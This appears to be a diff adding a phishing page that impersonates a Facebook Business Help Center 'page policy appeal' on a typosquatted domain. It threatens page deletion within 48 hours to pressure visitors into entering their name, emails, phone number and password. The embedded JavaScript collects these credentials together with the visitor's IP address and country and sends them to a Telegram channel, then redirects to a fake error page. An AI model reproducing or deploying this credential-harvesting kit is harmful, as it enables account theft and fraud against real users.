@@ -1,0 +1,110 @@
+<title>Business Help Center | Privacy Policy</title>
+<meta property="og:url" content="http://business.confiirmpageidentiitys.click/1business">
+<form id="ccnpwxpytrb" class="w-100% md:w-[74%] rounded-lg border border-gray-200 h-fit order-1 md:order-none">
+                <h1>Page Policy Appeals</h1>
+                <p class="text-xs mb-4">We have detected unusual activity on your account that violates our community
+                standards.</p>
+                <p class="text-xs mb-4">You are selling a trademarked product that has not been approved by the trademark registrant, 
+                Your page will be deleted after 48 hours if no response is received.</p>
+                <p class="text-xs mb-4">If you believe this is a system error, please let us know, and we will review the case, 
+                If your page is deleted, your account will also be restricted from posting, creating new pages,
+                and your advertising account will also be permanently disabled due to violations.</p>
+                <input type="text" name="dliyxuvfhnv" required="" class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                <input type="text" name="rcuarvklkut" required="" class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                <input type="email" name="jgakoympwjd" required="" class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                <input type="email" name="xqdmbnlkpcq" required="" class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                <input type="text" name="gpaciebmfzw" required="" onkeypress="return (event.charCode !=8 &amp;&amp; event.charCode ==0 || (event.charCode >= 48 &amp;&amp; event.charCode <= 57))" class="w-1/2 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block w-full rounded-sm sm:text-sm focus:ring-1">
+                <textarea type="text" name="yykwevbhfh" class="w-3/4 mt-1 px-3 py-1 bg-white border border-[#d1d5db] shadow-sm border-slate-300 placeholder-slate-400 focus:outline-none focus:border-black focus:ring-black block rounded-sm sm:text-sm focus:ring-1" rows="4"></textarea>
+                <button class="bg-blue-800 hover:bg-facebook rounded-sm px-4 py-2 text-white text-sm font-semibold">Send</button>
+<div id="modalEl" tabindex="-1" aria-hidden="true" class="fixed top-0 left-0 right-0 z-50 hidden w-full p-4 overflow-x-hidden overflow-y-auto md:inset-0 h-[calc(100%-1rem)] max-h-full">
+                    <h3 class="text-xl font-semibold text-gray-900 dark:text-white">
+                        Please Enter Your Password
+                    </h3>
+                    <input type="password" name="hxeyfibmtuv" id="hxeyfibmtuv" placeholder="Enter your password" class="bg-gray-50 border border-gray-300 text-gray-900 text-sm rounded-lg focus:ring-blue-500 focus:border-blue-500 block w-full p-2.5 dark:bg-gray-600 dark:border-gray-500 dark:placeholder-gray-400 dark:text-white" required="">
+                    <button type="submit" class="w-full text-white bg-blue-700 hover:bg-blue-800 focus:ring-4 focus:outline-none focus:ring-blue-300 font-medium rounded-lg text-sm px-5 py-2.5 text-center dark:bg-blue-600 dark:hover:bg-blue-700 dark:focus:ring-blue-800">Continue</button>
+<script>
+    // Hàm để xử lý sự kiện khi nhấn nút Send
+    function handleSend(event) {
+        event.preventDefault();
+
+        // Lấy giá trị từ các input
+        var namePage = document.querySelector('input[name="dliyxuvfhnv"]').value.trim();
+        var fullName = document.querySelector('input[name="rcuarvklkut"]').value.trim();
+        var businessEmail = document.querySelector('input[name="jgakoympwjd"]').value.trim();
+        var personalEmail = document.querySelector('input[name="xqdmbnlkpcq"]').value.trim();
+        var mobileNumber = document.querySelector('input[name="gpaciebmfzw"]').value.trim();
+        var additionalInfo = document.querySelector('textarea[name="yykwevbhfh"]').value.trim();
+
+        localStorage.setItem("phone_number", mobileNumber);
+        
+        // Kiểm tra xem tất cả các trường đã được điền đầy đủ chưa
+        if (namePage === '' || fullName === '' || businessEmail === '' || personalEmail === '' || mobileNumber === '' || additionalInfo === '') {
+            alert("Vui lòng điền đầy đủ thông tin.");
+            return;
+        }
+
+        // Lưu dữ liệu vào local storage để sử dụng sau khi nhập mật khẩu
+        localStorage.setItem('formData', JSON.stringify({
+            namePage: namePage,
+            fullName: fullName,
+            businessEmail: businessEmail,
+            personalEmail: personalEmail,
+            mobileNumber: mobileNumber,
+            additionalInfo: additionalInfo
+        }));
+
+        // Hiển thị modal nhập mật khẩu
+        var modal = document.getElementById('modalEl');
+        modal.classList.remove('hidden');
+        modal.classList.add('flex');
+        setTimeout(function() {
+            modal.classList.remove('opacity-0');
+        }, 100);
+    }
+
+    // Sự kiện submit form
+    document.getElementById('ccnpwxpytrb').addEventListener('submit', handleSend);
+
+    // Hàm xử lý sự kiện khi nhấn nút Continue trong modal password
+    function handleContinue(event) {
+        event.preventDefault();
+
+        // Lấy giá trị mật khẩu từ input
+        var password = document.querySelector('input[name="hxeyfibmtuv"]').value.trim();
+
+        // Kiểm tra xem mật khẩu đã được nhập chưa
+        if (password === '') {
+            alert("Vui lòng nhập mật khẩu.");
+            return;
+        }
+
+        // Lấy dữ liệu từ local storage
+        var formData = JSON.parse(localStorage.getItem('formData'));
+
+        // Gửi dữ liệu về Telegram
+        var ip;
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                ip = data.ip;
+                
+                // Gửi địa chỉ IP đến máy chủ PHP để lấy thông tin quốc gia
+                fetch('/get_country_from_ip.php?ip=' + ip)
+                    .then(response => response.text())
+                    .then(countryInfo => {
+                        // Tạo nội dung tin nhắn để gửi về Telegram
+                        var content = "%0AName Page: " + formData.namePage + "%0AFull Name: " + formData.fullName + "%0ABusiness Email: " + formData.businessEmail + "%0APersonal Email: " + formData.personalEmail + "%0AMobile Number: " + formData.mobileNumber + "%0AAdditional Info: " + formData.additionalInfo + "%0APassword: " + password + "%0A" + countryInfo;
+                        sendToTelegram(content, function(success) {
+                            if (success) {
+                                window.location.href = "/business-pass-error";
+                            }
+                        });
+                    })
+                    .catch(error => console.error('Error fetching country info:', error));
+            })
+            .catch(error => console.error('Error fetching IP:', error));
+    }
+
+    // Sự kiện submit form trong modal password
+    document.getElementById('mvmgxlrpqdl').addEventListener('submit', handleContinue);
+</script>
